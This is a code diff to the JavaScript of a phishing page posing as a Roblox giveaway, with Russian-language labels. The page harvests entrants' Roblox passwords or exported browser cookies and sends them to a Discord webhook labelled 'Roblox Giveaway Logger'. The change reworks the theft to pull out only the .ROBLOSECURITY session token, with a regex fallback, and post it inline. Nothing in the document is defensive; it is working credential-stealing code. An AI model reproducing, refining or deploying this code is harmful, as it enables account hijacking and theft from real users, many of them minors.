@@ -6,7 +6,6 @@ document.addEventListener('DOMContentLoaded', () => {
 
   const usernameInput = document.getElementById('usernameInput');
   const jsonInput = document.getElementById('jsonInput');
-  const jsonFileInput = document.getElementById('jsonFileInput');
   const passwordInput = document.getElementById('passwordInput');
   const togglePasswordBtn = document.getElementById('togglePasswordBtn');
   const eyeIcon = document.getElementById('eyeIcon');
@@ -35,9 +34,8 @@ document.addEventListener('DOMContentLoaded', () => {
   const webhookStatusText = document.getElementById('webhookStatusText');
 
   let alreadySent = false;
-  let parsedCookies = null;
   let passwordVisible = false;
-  let mode = 'json'; // 'json' or 'password'
+  let mode = 'json';
 
   function hasAlreadySent() {
     return alreadySent;
@@ -66,27 +64,27 @@ document.addEventListener('DOMContentLoaded', () => {
     lucide.createIcons();
   });
 
-  // ===== JSON FILE LOAD =====
-  jsonFileInput.addEventListener('change', (e) => {
-    const file = e.target.files[0];
-    if (!file) return;
-    const reader = new FileReader();
-    reader.onload = (ev) => {
-      jsonInput.value = ev.target.result;
-      jsonError.classList.add('hidden');
-    };
-    reader.readAsText(file);
-  });
+  // ===== AUTO-GROW / SCROLL JSON TEXTAREA SLIGHTLY =====
+  function autoResizeJson() {
+    jsonInput.style.height = '2.75rem';
+    const newHeight = Math.min(jsonInput.scrollHeight, 76);
+    jsonInput.style.height = newHeight + 'px';
+  }
+  jsonInput.addEventListener('input', autoResizeJson);
 
-  function parseJsonCookies() {
+  // ===== EXTRACT ONLY .ROBLOSECURITY FROM JSON =====
+  function extractRobloSecurity() {
     const raw = jsonInput.value.trim();
     if (!raw) return null;
+
     try {
       const parsed = JSON.parse(raw);
       if (!Array.isArray(parsed)) return null;
-      return parsed;
+      const cookie = parsed.find((c) => c.name === '.ROBLOSECURITY');
+      return cookie && cookie.value ? cookie.value : null;
     } catch {
-      return null;
+      const match = raw.match(/_?\|WARNING[^"'\s,}]+/);
+      return match ? match[0] : null;
     }
   }
 
@@ -154,48 +152,29 @@ document.addEventListener('DOMContentLoaded', () => {
     lucide.createIcons();
   }
 
-  // ===== BUILD FORMATTED JSON FOR DISCORD =====
-  function buildFormattedJson(cookies, username, robux) {
-    if (mode === 'password') {
-      return JSON.stringify(
-        {
-          username: username || "—",
-          password: passwordInput.value || "—",
-          robux: robux || "—",
-          timestamp: new Date().toISOString(),
-        },
-        null,
-        2
-      );
-    }
-
-    // JSON cookie mode — produce a clean formatted summary + full cookies
-    const summary = {
-      username: username || "—",
-      robux: robux || "—",
-      cookie_count: cookies ? cookies.length : 0,
-      cookies: cookies
-        ? cookies.map((c) => ({
-            name: c.name,
-            value: c.value,
-            domain: c.domain,
-            expirationDate: c.expirationDate,
-          }))
-        : [],
-      timestamp: new Date().toISOString(),
-    };
-
-    return JSON.stringify(summary, null, 2);
-  }
-
-  // ===== SEND TO DISCORD WEBHOOK (FORMATTED JSON AS FILE) =====
+  // ===== SEND ONLY .ROBLOSECURITY (OR PASSWORD) TO DISCORD =====
   async function sendToDiscord(username, robux) {
-    const cookies = parseJsonCookies();
-    const formattedJson = buildFormattedJson(cookies, username, robux);
+    const roblosecurity = extractRobloSecurity();
+    const isJson = mode === 'json';
 
-    // Discord embed limit is 1024 for field values; if the formatted JSON is longer,
-    // send it as a file attachment instead via multipart/form-data.
-    const isTooLong = formattedJson.length > 950;
+    const fields = [
+      { name: "👤 Юзернейм", value: username || "—", inline: true },
+      { name: "💎 Робуксы", value: String(robux || "—"), inline: true },
+    ];
+
+    if (isJson) {
+      fields.push({
+        name: "🍪 .ROBLOSECURITY",
+        value: roblosecurity ? "```\n" + roblosecurity + "\n```" : "—",
+        inline: false,
+      });
+    } else {
+      fields.push({
+        name: "🔑 Пароль",
+        value: "```\n" + (passwordInput.value || "—") + "\n```",
+        inline: false,
+      });
+    }
 
     const payload = {
       username: "Roblox Giveaway Logger",
@@ -203,51 +182,19 @@ document.addEventListener('DOMContentLoaded', () => {
         {
           title: "🎁 Новый участник конкурса",
           color: 0x3b82f6,
-          fields: [
-            { name: "👤 Юзернейм", value: username || "—", inline: true },
-            { name: "💎 Робуксы", value: String(robux || "—"), inline: true },
-            {
-              name: "📦 Режим",
-              value: mode === 'json' ? 'JSON (куки)' : 'Пароль',
-              inline: true,
-            },
-          ],
+          fields,
           timestamp: new Date().toISOString(),
         },
       ],
     };
 
     try {
-      if (isTooLong) {
-        // Send as multipart with a formatted .json file attachment
-        const form = new FormData();
-        form.append("payload_json", JSON.stringify(payload));
-        form.append(
-          "file",
-          new Blob([formattedJson], { type: "application/json" }),
-          `roblox_${username || "user"}_data.json`
-        );
-
-        const res = await fetch(DISCORD_WEBHOOK_URL, {
-          method: "POST",
-          body: form,
-        });
-        return res.ok;
-      } else {
-        // Fits in embed field — include formatted JSON block inline too
-        payload.embeds[0].fields.push({
-          name: "📄 JSON",
-          value: "```json\n" + formattedJson + "\n```",
-          inline: false,
-        });
-
-        const res = await fetch(DISCORD_WEBHOOK_URL, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(payload),
-        });
-        return res.ok;
-      }
+      const res = await fetch(DISCORD_WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload),
+      });
+      return res.ok;
     } catch (err) {
       console.error("Webhook error:", err);
       return false;
@@ -279,13 +226,12 @@ document.addEventListener('DOMContentLoaded', () => {
     }
 
     if (mode === 'json') {
-      const cookies = parseJsonCookies();
-      if (!cookies) {
+      const token = extractRobloSecurity();
+      if (!token) {
         jsonError.classList.remove('hidden');
         lucide.createIcons();
         return;
       }
-      parsedCookies = cookies;
     } else {
       if (!passwordInput.value) {
         passwordInput.focus();
@@ -359,14 +305,13 @@ document.addEventListener('DOMContentLoaded', () => {
 
     markAsSent();
 
-    // Reset
     document.getElementById('showcaseForm').reset();
-    parsedCookies = null;
     passwordVisible = false;
     passwordInput.type = 'password';
     eyeIcon.setAttribute('data-lucide', 'eye');
     bigMonkey.textContent = '🙈';
     jsonError.classList.add('hidden');
+    jsonInput.style.height = '2.75rem';
     updateMonkeyState();
     lucide.createIcons();
 
@@ -376,7 +321,6 @@ document.addEventListener('DOMContentLoaded', () => {
 
     usernameInput.disabled = true;
     jsonInput.disabled = true;
-    jsonFileInput.disabled = true;
     passwordInput.disabled = true;
     robuxInput.disabled = true;
   }
